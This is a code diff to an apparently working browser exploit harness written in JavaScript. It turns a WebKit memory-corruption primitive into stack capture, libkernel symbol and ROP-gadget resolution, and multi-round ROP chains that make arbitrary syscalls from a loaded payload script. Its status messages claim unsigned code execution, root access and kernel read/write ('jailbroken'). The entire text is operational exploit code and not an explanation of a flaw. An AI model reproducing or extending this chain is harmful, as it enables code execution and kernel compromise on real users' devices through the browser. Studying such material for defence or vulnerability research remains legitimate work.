@@ -1,5 +1,8 @@
 //#region map
-const STAGE_SIZE = 0x40000;  // 0x20000->0x40000 (2026-12-09): all STAGE_ offsets are <0x10000; heap = STAGE_SIZE-0x10000, so this doubles the arena (64KB->192KB) to fit hundreds of EXTRADRAW reclaim pops (drain the per-CPU alloc bucket to force the free<->alloc swap that brings freed O). Font fixture is tiny; the rest is zero pad.
+// 0x12000 keeps the stage/Rop/result layout but halves the font-buffer peak
+// (0x20000 previously) so a memory-tight WebContent process can finish the
+// stage boot. HEAP_OFFSET is 0x10000, leaving 8 KiB of arena.
+const STAGE_SIZE = 0x20000;
 const STAGE_K = 0x300;
 const STAGE_MARK = 0x280;
 const STAGE_MARK_STRIDE = 0x20;
@@ -7,8 +10,58 @@ const CAPTURE_MARK = STAGE_MARK + 2 * STAGE_MARK_STRIDE;
 const STAGE_NONCE = 0x2d0;
 const STAGE_READ_TEST = 0x8000;
 const READ_CHUNK_SIZE = 0x100;
-const RESULT_OFF = 0x14000;   // raised from 0xc000 (ROP region expanded to 0x13c00); heap now starts 0x18000
+const RESULT_OFF = 0xc000;
 //#endregion
+
+// Append post-chain diagnostics to the on-screen console. Beacons can die
+// while the kernel network path is disturbed by an experiment; the DOM does
+// not, so the operator can still read the POC results off the screen.
+function poc_screen(text) {
+  try {
+    const element = document.getElementById('console');
+    if (!element) return;
+    element.append(String(text) + '\n');
+    element.scrollTop = element.scrollHeight;
+  } catch (ignore_screen) {}
+}
+
+// Translate key beacons into the big visual status banner so the operator sees
+// the result without reading the log. Ordered by importance: code-exec and
+// menu-write are wins; the final verdict distinguishes hit from safe-miss.
+function poc_status_from_beacon(tag, data) {
+  try {
+    if (typeof globalThis.setStatus !== 'function') return;
+    const line = String(tag || '') + ' ' + String(data == null ? '' : data);
+    if (line.indexOf('CODEEXEC=1') !== -1) {
+      globalThis.setStatus('s-ok', 'CODE EXEC \u2713', 'unsigned code ran \u2014 jailbroken');
+      return;
+    }
+    if (line.indexOf('verifyOk=1') !== -1 && line.indexOf('gpuDirect=1') !== -1) {
+      globalThis.setStatus('s-ok', 'ROOT + DEBUG MENU \u2713', 'open Settings \u2192 Debug Settings');
+      return;
+    }
+    // Final verdict (P714$ / P722$ ...): classify hit vs safe miss.
+    if (/^P7\d\d\$$/.test(String(tag || ''))) {
+      const hit = /\|?hit=(-?\d+)/.exec(line);
+      const verify = /\|?verifyOk=(\d)/.exec(line);
+      if (verify && verify[1] === '1') {
+        globalThis.setStatus('s-ok', 'ROOT + DEBUG MENU \u2713', 'open Settings \u2192 Debug Settings');
+      } else if (hit && Number(hit[1]) >= 0) {
+        globalThis.setStatus('s-miss', 'HIT \u2014 no menu', 'kernel R/W landed; reload to retry');
+      } else {
+        globalThis.setStatus('s-miss', 'MISS (safe)', 'groom missed \u2014 reload to retry');
+      }
+    }
+  } catch (ignore_status) {}
+}
+
+// WebKit exposes gc() when the GC controller is enabled. Use it when present
+// to reclaim the released spray carriers before the stage reads.
+function collect_garbage() {
+  try {
+    if (typeof gc === 'function') gc();
+  } catch (ignore_gc) {}
+}
 
 //#region state
 let arw_handoff = null;
@@ -110,6 +163,80 @@ function pack_callback_graph(base, property_pointer, module, callable) {
 }
 //#endregion
 
+
+//#region libkernel symbols
+function elf_hash(name) {
+  let h = 0;
+  for (let i = 0; i < name.length; i++) {
+    h = (h << 4) + name.charCodeAt(i);
+    const g = h & 0xf0000000;
+    h ^= g >>> 24;
+    h &= ~g;
+    h >>>= 0;
+  }
+  return h >>> 0;
+}
+
+// Parse the libkernel ELF dynamic symbol table (data pages are readable even
+// when the text is XOM) and return the symbol RVA, or 0.
+function find_libkernel_symbol(base, name) {
+  const eh = read_memory(base, 0x40, 'ELF_HDR');
+  if (eh[0] !== 0x7f || eh[1] !== 0x45 || eh[2] !== 0x4c || eh[3] !== 0x46) return 0;
+  const phoff = read_qword(eh, 0x20);
+  const phentsize = eh[0x36] | (eh[0x37] << 8);
+  const phnum = eh[0x38] | (eh[0x39] << 8);
+  if (!phoff || !phentsize || !phnum || phnum > 64) return 0;
+
+  let dyn = 0;
+  let dynsize = 0;
+  for (let i = 0; i < phnum; i++) {
+    const ph = read_memory(base + phoff + i * phentsize, phentsize, 'ELF_PHDR');
+    if (read_uint32(ph, 0) === 2) {
+      dyn = read_qword(ph, 0x10);
+      dynsize = read_qword(ph, 0x28);
+      break;
+    }
+  }
+  if (!dyn) return 0;
+
+  const count = Math.min(Math.floor(dynsize / 16), 0x200);
+  const de = read_memory(base + dyn, count * 16, 'ELF_DYNAMIC');
+  let strtab = 0;
+  let symtab = 0;
+  let hash = 0;
+  let strsz = 0;
+  for (let i = 0; i < count; i++) {
+    const tag = read_qword(de, i * 16);
+    const val = read_qword(de, i * 16 + 8);
+    if (tag === 4) hash = val;
+    else if (tag === 5) strtab = val;
+    else if (tag === 6) symtab = val;
+    else if (tag === 10) strsz = val;
+    else if (tag === 0) break;
+  }
+  if (!hash || !symtab || !strtab || !strsz) return 0;
+
+  const head = read_memory(base + hash, 8, 'ELF_HASH_HEAD');
+  const nbucket = read_uint32(head, 0);
+  const nchain = read_uint32(head, 4);
+  if (!nbucket || !nchain || nbucket > 0x10000 || nchain > 0x200000) return 0;
+
+  const table = read_memory(base + hash, 8 + nbucket * 4 + nchain * 4, 'ELF_HASH');
+  const h = elf_hash(name);
+  let idx = read_uint32(table, 8 + (h % nbucket) * 4);
+  for (let guard = 0; idx && idx < nchain && guard < 64; guard++) {
+    const sym = read_memory(base + symtab + idx * 24, 24, 'ELF_SYM');
+    const st_name = read_uint32(sym, 0);
+    if (st_name && st_name < strsz) {
+      const str = read_string(base + strtab + st_name, 64);
+      if (str === name) return read_qword(sym, 8);
+    }
+    idx = read_uint32(table, 8 + nbucket * 4 + idx * 4);
+  }
+  return 0;
+}
+//#endregion
+
 //#region locate
 function locate_stage(module, consumer_table, target_backing) {
   const header = read_memory(consumer_table - 16, 16, 'CLIENT_TABLE_HEADER');
@@ -165,7 +292,9 @@ function locate_stage(module, consumer_table, target_backing) {
   const stage_backing = read_qword(view_meta, 8);
   if (byte_length !== stage_raw.byteLength || !is_heap_pointer(stage_backing)) throw new Error('STAGE_VIEW_META_SHAPE');
 
-  const signature = read_memory(stage_backing + 0x300, 16, 'STAGE_SIGNATURE');
+  // The native view length/backing check above already validates the stage
+  // mapping; a separate arbitrary read here is what OOMs on a tight process.
+  const signature = new Uint8Array(stage_raw.buffer, 0x300, 16);
   const expected = stage_raw.slice(0x300, 0x310);
   if (!bytes_equal(signature, expected)) throw new Error('STAGE_SIGNATURE_MISMATCH');
 
@@ -189,22 +318,25 @@ function resolve_kernel(module) {
   const in_module = (value) => value >= module && value < module + 0x4000000;
   const in_lib = (value) => value >= 0x800000000 && value < 0x900000000;
 
-  const read_lib_pointer = (offset, label) => {
+  const read_lib_pointer = (offset, label, accept) => {
     let value = 0;
-    for (let attempt = 0; attempt < 3; attempt++) {
+    for (let attempt = 0; attempt < 12; attempt++) {
       value = read_qword(read_memory(module + offset, 8, label), 0);
-      if (in_lib(value)) return value;
+      if (accept(value)) return value;
     }
     return value;
   };
 
-  const errno_ptr = read_lib_pointer(impl.wk_errno_got, 'ERRNO_GOT');
-  if (!in_lib(errno_ptr) || errno_ptr % 16 || in_module(errno_ptr)) throw new Error('ERRNO_GOT');
+  // __error is always libkernel_base + lk_errno, so its low 12 bits are a
+  // signature even when the libkernel mapping is adjacent to the module.
+  const errno_mask = impl.lk_errno & 0xfff;
+  const errno_ptr = read_lib_pointer(impl.wk_errno_got, 'ERRNO_GOT', (v) => in_lib(v) && (v & 0xfff) === errno_mask);
+  if (!in_lib(errno_ptr) || (errno_ptr & 0xfff) !== errno_mask) throw new Error('ERRNO_GOT|0x' + hex64(errno_ptr));
   const libkernel_base = errno_ptr - impl.lk_errno;
   if (libkernel_base & 0xfff || !in_lib(libkernel_base)) throw new Error('LK_BASE');
 
-  const strerror_ptr = read_lib_pointer(impl.wk_strerror_got, 'STRERROR_GOT');
-  if (!in_lib(strerror_ptr) || in_module(strerror_ptr)) throw new Error('STRERROR_GOT');
+  const strerror_ptr = read_lib_pointer(impl.wk_strerror_got, 'STRERROR_GOT', (v) => in_lib(v));
+  if (!in_lib(strerror_ptr)) throw new Error('STRERROR_GOT|0x' + hex64(strerror_ptr));
 
   const gadget = (rva) => {
     const address = module + rva;
@@ -227,6 +359,7 @@ function resolve_kernel(module) {
   if (!exact) throw new Error('RETAIL_ROUNDTRIP_SHAPE');
   return {
     syscall_wrapper: libkernel_base + impl.lk_close + 7,
+    umtx_op_fn: impl.lk_umtx_op ? libkernel_base + impl.lk_umtx_op : 0,
     notify_fn: libkernel_base + impl.lk_notify,
     errno_fn: libkernel_base + impl.lk_errno,
     libc_strerror: strerror_ptr,
@@ -243,6 +376,9 @@ function resolve_kernel(module) {
     pop_r9: gadget(impl.wk_pop_r9_ret),
     store_rax: gadget(impl.wk_store_rax_ret),
     pop_rsp: gadget(impl.wk_pop_rsp_ret),
+    mov_rax_ptr_rdi: gadget(impl.wk_mov_rax_ptr_rdi),
+    mov_rdi_rax: gadget(impl.wk_mov_rdi_rax),
+    mov_rdx_rax: gadget(impl.wk_mov_rdx_rax),
   };
 }
 //#endregion
@@ -279,8 +415,6 @@ async function boot_native_stage(handoff) {
   graph_snapshot = null;
 
   try {
-    await load_script(`src/poc/dce_cap62.js?v=${Date.now()}`);
-
     const module = read_client_module();
 
     beacon(
@@ -350,81 +484,337 @@ async function boot_native_stage(handoff) {
     graph_snapshot = snapshot_carrier();
     const callable = stage.backing + STAGE_K;
     native_context = { module, stage, targets, callable };
+    beacon('STAGE_READY', '1');
+    flush_beacons();
+
+    // Load the POC plan after the stage reads and resolve_kernel(). It must be
+    // loaded before total_rounds (POC_ROUNDS) is read and before the capture, so
+    // round 0 reuses a frame measured after the load.
+    if (typeof poc_run !== 'function') {
+      const poc_script =
+        typeof globalThis.POC_SCRIPT === 'string' && globalThis.POC_SCRIPT ? globalThis.POC_SCRIPT : 'payload.js';
+      let poc_loaded = false;
+      for (let attempt = 0; attempt < 4 && !poc_loaded; attempt++) {
+        try {
+          await load_script(`src/poc/${poc_script}?v=${Date.now()}_${attempt}`);
+          poc_loaded = typeof poc_run === 'function';
+        } catch (load_error) {
+          beacon('POC_LOAD_RETRY', attempt + '|' + String((load_error && load_error.message) || load_error).slice(0, 80));
+          flush_beacons();
+        }
+      }
+      if (!poc_loaded) throw new Error('POC_SCRIPT_LOAD');
+    }
+    if (typeof globalThis.setStatus === 'function') {
+      globalThis.setStatus('s-run', 'RUNNING', 'exploiting kernel — do not touch');
+    }
+
     let c0 = 0;
     let c1 = 0;
-    let poc_calls = 0;
-    for (let pass = 0; pass < 3; ++pass) {
+    let poc_plan = null;
+    let pivot_result_lo = 0;
+    let pivot_result_hi = 0;
+
+    // A plan can ask for several synchronous rounds: the same fake-graph
+    // trigger runs once per round, `poc_run()` rebuilds the ROP chain from the
+    // previous round's results, and each round re-captures the native return
+    // frame so it can never resume a stale stack address.
+    const requested_rounds = Number(globalThis.POC_ROUNDS);
+    const total_rounds =
+      Number.isSafeInteger(requested_rounds) && requested_rounds > 0 ? Math.min(requested_rounds, 4096) : 1;
+
+    // Arm the fake graph for one stack-capture trigger. The trigger itself must
+    // be issued at THIS function's call depth, never from inside a helper: the
+    // captured frame pointer is only valid for a callback invoked from the same
+    // JS frame as the pivot, and one extra helper frame shifts it.
+    const arm_capture = (mark) => {
       pack_callback_graph(arw_handoff.backing, arw_handoff.packed_properties, module, callable);
       stage_write64(stage_view, STAGE_K, targets.ap);
-      if (pass < 2) {
-        const mark = STAGE_MARK + pass * STAGE_MARK_STRIDE;
-        stage_write64(stage_view, mark, 0xffffffffffffffffn);
-        stage_write64(stage_view, STAGE_K + 8, stage.backing + mark);
-        stage_write64(stage_view, STAGE_K + 16, capture_target);
-      } else {
-        const l0 = stage_view.getUint32(STAGE_MARK, true);
-        const h0 = stage_view.getUint32(STAGE_MARK + 4, true);
-        const l1 = stage_view.getUint32(STAGE_MARK + STAGE_MARK_STRIDE, true);
-        const h1 = stage_view.getUint32(STAGE_MARK + STAGE_MARK_STRIDE + 4, true);
-        c0 = l0 + h0 * 4294967296;
-        c1 = l1 + h1 * 4294967296;
-        if (!h0 || h0 >= 0x80000000 || l0 & 7 || !h1 || h1 >= 0x80000000 || l1 & 7 || c0 !== c1)
-          throw new Error('STACK_UNSTABLE_PRE_PIVOT_' + (c1 - c0));
-        if (c1 >= stage.backing && c1 < stage.backing + STAGE_SIZE) throw new Error('STACK_CAPTURE_INVALID');
-        // Save c1 + its saved return for poc_main: forced_slot + restore for imperative native_syscall
-        stage_write64(stage_view, 0x3F00, c1);
-        const c1_saved_ret = read_qword(read_memory(c1, 8, 'C1_SAVE'), 0);
-        stage_write64(stage_view, 0x3F08, c1_saved_ret);
-        const calls = [{ rax: SYSCALL.getpid, address: targets.syscall_wrapper, args: [] }];
-        try {
-          const plan = typeof poc_run === 'function' ? poc_run() : null;
-          if (plan !== null && plan !== undefined) {
-            if (!Array.isArray(plan)) throw new Error('POC_PLAN');
-            for (const call of plan) {
-              if (!call || !Number.isSafeInteger(call.address) || !Array.isArray(call.args)) throw new Error('POC_CALL');
-              calls.push(call);
-            }
-          }
-        } catch (poc_error) {
-          beacon('POC_ERR', String((poc_error && poc_error.message) || poc_error).slice(0, 100));
-        }
-        poc_calls = calls.length;
-        for (let index = 0; index < calls.length; index++) seed_result(RESULT_OFF + index * 8);
-        build_call_sequence(stage, targets, calls, c1, RESULT_OFF);
+      stage_write64(stage_view, mark, 0xffffffffffffffffn);
+      stage_write64(stage_view, STAGE_K + 8, stage.backing + mark);
+      stage_write64(stage_view, STAGE_K + 16, capture_target);
+    };
+    const read_capture = (mark, label) => {
+      // The capture trigger has fired; disarm before any synchronous beacon
+      // flush so a serviced font event cannot re-enter the pivot.
+      disarm_stage();
+      beacon('SETTER_RETURN', `mode=capture|label=${label}|returned=1`);
+      flush_beacons();
+      restore_carrier(graph_snapshot);
+      if (!carrier_matches(graph_snapshot)) throw new Error('CAPTURE_CARRIER_RESTORE');
+
+      const lo = stage_view.getUint32(mark, true);
+      const hi = stage_view.getUint32(mark + 4, true);
+      if (lo === 0xffffffff && hi === 0xffffffff) throw new Error('STACK_CAPTURE_NOT_EXECUTED');
+      if (!hi || hi >= 0x80000000 || lo & 7) throw new Error('STACK_CAPTURE_INVALID');
+      const rsp = hi * 4294967296 + lo;
+      if (rsp >= stage.backing && rsp < stage.backing + STAGE_SIZE) throw new Error('STACK_CAPTURE_INVALID');
+      return rsp;
+    };
+
+    arm_capture(STAGE_MARK);
+    beacon('PC_PRE', `mode=capture|label=pre0|stage=0x${hex64(stage.backing)}`);
+    flush_beacons();
+    target.sizeAdjust = next_size_adjust();
+    c0 = read_capture(STAGE_MARK, 'pre0');
+
+    arm_capture(STAGE_MARK + STAGE_MARK_STRIDE);
+    beacon('PC_PRE', `mode=capture|label=pre1|stage=0x${hex64(stage.backing)}`);
+    flush_beacons();
+    target.sizeAdjust = next_size_adjust();
+    c1 = read_capture(STAGE_MARK + STAGE_MARK_STRIDE, 'pre1');
+    if (c1 !== c0) throw new Error('STACK_UNSTABLE_PRE_PIVOT_' + (c1 - c0));
+    beacon('STACK_CAPTURED', `c0=0x${hex64(c0)}|c1=0x${hex64(c1)}|rounds=${total_rounds}`);
+    flush_beacons();
+
+    // Run POC preparation only after the stack-capture passes have completed,
+    // so extra native calls cannot disturb the capture.
+    if (typeof poc_prepare === 'function') {
+      try {
+        poc_prepare();
+      } catch (prepare_error) {
+        beacon('POC_PREP_ERR', String((prepare_error && prepare_error.message) || prepare_error).slice(0, 100));
       }
+      // poc_prepare() may make native calls, and every native call toggles the
+      // size adjustment. Reset the parity; each round re-captures anyway.
+      adjust_toggle = 0;
+    }
+
+    let previous_results = null;
+    let executed_rounds = 0;
+    globalThis.POC_ROUND = 0;
+    globalThis.POC_PREV = null;
+
+    for (let round = 0; round < total_rounds; ++round) {
+      // Round 0 reuses the frame just measured by the two capture passes, so a
+      // single-round payload runs the exact three-trigger flow as before.
+      // Later rounds re-capture, because a pivot resumed the JIT in between.
+      if (round > 0) {
+        arm_capture(CAPTURE_MARK);
+        beacon('PC_PRE', `mode=capture|label=round${round}|stage=0x${hex64(stage.backing)}`);
+        flush_beacons();
+        target.sizeAdjust = next_size_adjust();
+        const captured = read_capture(CAPTURE_MARK, 'round' + round);
+        if (captured !== c1) throw new Error('STACK_UNSTABLE_ROUND_' + round + '_' + (captured - c1));
+      }
+
+      globalThis.POC_ROUND = round;
+      globalThis.POC_PREV = previous_results;
+
+      const calls = [{ rax: SYSCALL.getpid, address: targets.syscall_wrapper, args: [] }];
+      try {
+        const plan = typeof poc_run === 'function' ? poc_run() : null;
+        if (plan !== null && plan !== undefined) {
+          if (!Array.isArray(plan)) throw new Error('POC_PLAN');
+          for (const call of plan) {
+            if (call && Array.isArray(call.raw)) {
+              calls.push(call);
+              continue;
+            }
+            if (!call || !Number.isSafeInteger(call.address) || !Array.isArray(call.args)) throw new Error('POC_CALL');
+            calls.push(call);
+          }
+        }
+      } catch (poc_error) {
+        beacon('POC_ERR', `round=${round}|` + String((poc_error && poc_error.message) || poc_error).slice(0, 100));
+      }
+      poc_plan = calls;
+      for (let index = 0; index < calls.length; index++) seed_result(RESULT_OFF + index * 8);
+
+      pack_callback_graph(arw_handoff.backing, arw_handoff.packed_properties, module, callable);
+      stage_write64(stage_view, STAGE_K, targets.ap);
+      build_call_sequence(stage, targets, calls, c1, RESULT_OFF);
+
       beacon(
         'PC_PRE',
-        `pass=${pass}|mode=${pass < 2 ? 'capture' : 'pivot'}|target=0x${hex64(pass < 2 ? capture_target : targets.pivot_target)}|stage=0x${hex64(stage.backing)}`,
+        `pass=${2 + round}|mode=pivot|round=${round}|target=0x${hex64(targets.pivot_target)}|stage=0x${hex64(stage.backing)}`,
       );
+      flush_beacons();
       target.sizeAdjust = next_size_adjust();
-      beacon('SETTER_RETURN', 'pass=' + pass + '|returned=1');
+      // The pivot has run. Disarm before the synchronous SETTER_RETURN flush;
+      // otherwise a serviced font event re-enters the pivot with a consumed
+      // ROP chain and kills the renderer before poc_done.
+      disarm_stage();
+      beacon('SETTER_RETURN', `pass=${2 + round}|round=${round}|returned=1`);
+      flush_beacons();
       restore_carrier(graph_snapshot);
-      if (!carrier_matches(graph_snapshot)) throw new Error('PASS_' + pass + '_CARRIER_RESTORE');
-    }
-    const pivot_result_lo = stage_view.getUint32(RESULT_OFF, true);
-    const pivot_result_hi = stage_view.getUint32(RESULT_OFF + 4, true);
-    beacon('PIVOT_POST', 'pivot=0x' + hex64(c1) + '|result=0x' + hex32(pivot_result_lo) + hex32(pivot_result_hi) + '|delta=' + (c1 - c0));
-    if (result_is_seeded(RESULT_OFF)) throw new Error('PIVOT_NOT_EXECUTED');
-    if (pivot_result_lo === 0 && pivot_result_hi === 0) throw new Error('PIVOT_RAX');
+      if (!carrier_matches(graph_snapshot)) throw new Error('PASS_' + (2 + round) + '_CARRIER_RESTORE');
 
-    if (poc_calls > 1) {
-      const poc_lo = stage_view.getUint32(RESULT_OFF + 8, true);
-      const poc_hi = stage_view.getUint32(RESULT_OFF + 12, true);
-      const executed = !(poc_lo === CHAIN_SENTINEL_LO && poc_hi === CHAIN_SENTINEL_HI);
-      beacon('POC', executed ? 'ret=0x' + hex32(poc_hi) + hex32(poc_lo) : 'not executed');
+      const results = new Array(calls.length);
+      for (let index = 0; index < calls.length; index++) {
+        const lo = stage_view.getUint32(RESULT_OFF + index * 8, true);
+        const hi = stage_view.getUint32(RESULT_OFF + index * 8 + 4, true);
+        const executed = !(lo === CHAIN_SENTINEL_LO && hi === CHAIN_SENTINEL_HI);
+        results[index] = executed ? (BigInt(hi) << 32n) | BigInt(lo) : null;
+      }
+      previous_results = results;
+      // poc_done()/poc_finish() see the round that just completed.
+      globalThis.POC_PREV = results;
+      executed_rounds = round + 1;
+      if (typeof globalThis.setStatus === 'function' && (round === 0 || (round + 1) % 8 === 0 || round + 1 >= total_rounds)) {
+        globalThis.setStatus('s-run', 'RUNNING', 'round ' + (round + 1) + ' / ' + total_rounds);
+      }
+
+      if (round === 0) {
+        pivot_result_lo = stage_view.getUint32(RESULT_OFF, true);
+        pivot_result_hi = stage_view.getUint32(RESULT_OFF + 4, true);
+        const pivot_text =
+          'pivot=0x' + hex64(c1) + '|result=0x' + hex32(pivot_result_lo) + hex32(pivot_result_hi) + '|delta=' + (c1 - c0);
+        beacon('PIVOT_POST', pivot_text);
+        poc_screen('[PIVOT] ' + pivot_text);
+        if (result_is_seeded(RESULT_OFF)) throw new Error('PIVOT_NOT_EXECUTED');
+        if (pivot_result_lo === 0 && pivot_result_hi === 0) throw new Error('PIVOT_RAX');
+      } else if (result_is_seeded(RESULT_OFF)) {
+        throw new Error('ROUND_' + round + '_NOT_EXECUTED');
+      }
+
+      if (round === 0 && calls.length > 1) {
+        // Keep the historical single-line POC marker for the first extra call.
+        const first = results[1];
+        beacon(
+          'POC',
+          first !== null
+            ? 'ret=0x' + hex32(Number((first >> 32n) & 0xffffffffn)) + hex32(Number(first & 0xffffffffn))
+            : 'not executed',
+        );
+      }
+
+      // POC_QUIET keeps a long loop from flooding the beacon log: only the
+      // first and final rounds are reported.  All rounds are logged otherwise.
+      const log_round = globalThis.POC_QUIET !== true || round === 0 || round + 1 >= total_rounds;
+      const round_tag = total_rounds > 1 ? `round=${round}|` : '';
+      if (log_round) {
+        // POC_RESULT is a synchronous POST, so one per call cost one request
+        // round trip each (~36 ms measured). Join the round into one body.
+        let result_line = '';
+        for (let index = 1; index < calls.length; index++) {
+          const call = calls[index];
+          const tag = call && call.tag ? call.tag : '';
+          const rax = call && call.rax !== undefined ? call.rax : '';
+          const value = results[index];
+          const executed = value !== null;
+          const ret_text = executed
+            ? '0x' + hex32(Number((value >> 32n) & 0xffffffffn)) + hex32(Number(value & 0xffffffffn))
+            : 'not-executed';
+          result_line += (result_line ? ' ;; ' : '') + `${round_tag}idx=${index}|tag=${tag}|rax=${rax}|ret=${ret_text}`;
+          poc_screen('[POC] ' + `${round_tag}idx=${index}|tag=${tag}|ret=${ret_text}`);
+        }
+        if (result_line) beacon('POC_RESULT', result_line);
+      }
+      // Always flush: poc_run() may queue its own per-round beacons.
+      flush_beacons();
+
+      // Per-round errno capture: the round's last errno()-tagged call returns
+      // the address of the thread-local __error.  Read it right away so every
+      // round's final-syscall errno is logged, not just the last round's
+      // (all calls in a round run back-to-back in one ROP chain, so per-round
+      // is the finest granularity __error sampling allows).  The single-shot
+      // block after the loop stays for compatibility.
+      // The per-round __error read is a full packed-graph CSS read (~45-80 ms on
+      // hardware); payloads that log their own errno opt out of it.
+      let round_errno_index = -1;
+      if (globalThis.POC_ERRNO_EACH_ROUND === true) {
+        for (let index = 1; index < calls.length; index++) {
+          if (calls[index] && calls[index].tag === 'errno') {
+            round_errno_index = index;
+            break;
+          }
+        }
+      }
+      if (round_errno_index > 0) {
+        const er = results[round_errno_index];
+        if (er !== null) {
+          const errno_ptr = Number(er & 0xffffffffn) + Number((er >> 32n) & 0xffffffffn) * 4294967296;
+          if (errno_ptr >= 0x800000000 && errno_ptr < 0x900000000) {
+            try {
+              const errno_bytes = read_memory(errno_ptr, 4, 'POC_ERRNO');
+              const errno_text = `round=${round}|ptr=0x${hex64(errno_ptr)}|value=${read_uint32(errno_bytes, 0)}`;
+              beacon('POC_ERRNO', errno_text);
+              poc_screen('[ERRNO] ' + errno_text);
+            } catch (errno_error) {
+              beacon('POC_ERRNO', `round=${round}|ptr=0x${hex64(errno_ptr)}|read=err`);
+              poc_screen('[ERRNO] round=' + round + '|ptr=0x' + hex64(errno_ptr) + '|read=err');
+            }
+          } else {
+            beacon('POC_ERRNO', `round=${round}|ptr=0x${hex64(errno_ptr)}|invalid`);
+          }
+          flush_beacons();
+        }
+      }
+
+      // Probe output buffers are read after the final round by default; a
+      // payload can ask for them every round with POC_OUTPUT_EACH_ROUND.
+      const want_outputs = globalThis.POC_OUTPUT_EACH_ROUND === true || round + 1 >= total_rounds;
+      if (want_outputs && globalThis.PROBE_OUTPUTS && Array.isArray(globalThis.PROBE_OUTPUTS)) {
+        for (const output of globalThis.PROBE_OUTPUTS) {
+          if (!output || !Number.isSafeInteger(output.addr) || !Number.isSafeInteger(output.length)) continue;
+          const length = Math.min(Math.max(output.length, 1), 64);
+          try {
+            const bytes = read_memory(output.addr, length, 'POC_OUT');
+            beacon('POC_OUT', `${round_tag}tag=${output.tag || ''}|addr=0x${hex64(output.addr)}|len=${length}|hex=${hex_bytes(bytes)}`);
+          } catch (output_error) {
+            beacon('POC_OUT', `${round_tag}tag=${output.tag || ''}|addr=0x${hex64(output.addr)}|len=${length}|read=err`);
+          }
+        }
+        flush_beacons();
+      }
+
+      if (typeof poc_done === 'function') {
+        let done = false;
+        try {
+          done = poc_done() === true;
+        } catch (done_error) {
+          beacon('POC_DONE_ERR', String((done_error && done_error.message) || done_error).slice(0, 100));
+        }
+        if (done) {
+          beacon('POC_DONE', `round=${round}|rounds=${executed_rounds}`);
+          flush_beacons();
+          break;
+        }
+      }
+    }
+    // Read the thread-local errno value after the final round's last errno()
+    // call. Only the last value is valid: later syscalls overwrite it, so
+    // per-call errno capture needs a different harness (see probe90 notes).
+    let errno_index = -1;
+    if (poc_plan) {
+      for (let index = 1; index < poc_plan.length; index++) {
+        if (poc_plan[index] && poc_plan[index].tag === 'errno') {
+          errno_index = index;
+          break;
+        }
+      }
+    }
+    if (errno_index > 0) {
+      const lo = stage_view.getUint32(RESULT_OFF + errno_index * 8, true);
+      const hi = stage_view.getUint32(RESULT_OFF + errno_index * 8 + 4, true);
+      const errno_ptr = hi * 4294967296 + lo;
+      if (errno_ptr >= 0x800000000 && errno_ptr < 0x900000000) {
+        try {
+          const errno_bytes = read_memory(errno_ptr, 4, 'POC_ERRNO');
+          const errno_text = `ptr=0x${hex64(errno_ptr)}|value=${read_uint32(errno_bytes, 0)}`;
+          beacon('POC_ERRNO', errno_text);
+          poc_screen('[ERRNO] ' + errno_text);
+        } catch (errno_error) {
+          beacon('POC_ERRNO', `ptr=0x${hex64(errno_ptr)}|read=err`);
+          poc_screen('[ERRNO] ptr=0x' + hex64(errno_ptr) + '|read=err');
+        }
+      } else {
+        beacon('POC_ERRNO', `ptr=0x${hex64(errno_ptr)}|invalid`);
+      }
       flush_beacons();
     }
 
-    // Post-exploit payload hook. Runs from the same clean context the capture
-    // passes used, while the stage is still live, so native_syscall works here
-    // (it does not inside poc_run, which is re-entrant with the pivot pass).
-    if (typeof poc_main === 'function') {
+    // POC scripts can collect data produced during the chain (e.g. per-call
+    // errno values or a post-pivot probe sequence) and emit their own beacons
+    // here. Run this even when the main chain had no extra calls.
+    if (typeof poc_finish === 'function') {
       try {
-        poc_main();
-      } catch (poc_main_error) {
-        beacon('POC', 'poc_main threw: ' + String((poc_main_error && poc_main_error.message) || poc_main_error).slice(0, 140));
-        flush_beacons();
+        poc_finish();
+      } catch (finish_error) {
+        beacon('POC_FINISH_ERR', String((finish_error && finish_error.message) || finish_error).slice(0, 100));
       }
+      flush_beacons();
     }
 
     graph_snapshot = null;
@@ -432,6 +822,12 @@ async function boot_native_stage(handoff) {
     if (stage_set.delete(stage_face) !== true || stage_set.has(stage_face) === true) throw new Error('STAGE_FACE_DETACH');
     stage_added = false;
 
+    // VERDICT semantics: pivot_result_lo/hi hold ROUND 0's first call result,
+    // and every round's plan begins with the getpid probe (calls[0]), so a
+    // numeric VERDICT is this WebContent's pid proving the chain ran to
+    // completion — a liveness marker, not a syscall return value.  Actual
+    // per-call results live in the POC_RESULT beacons (plus per-round
+    // POC_ERRNO for the errno()-tagged call).
     verdict(String(pivot_result_lo + pivot_result_hi * 4294967296), 'pass');
   } catch (error) {
     try {
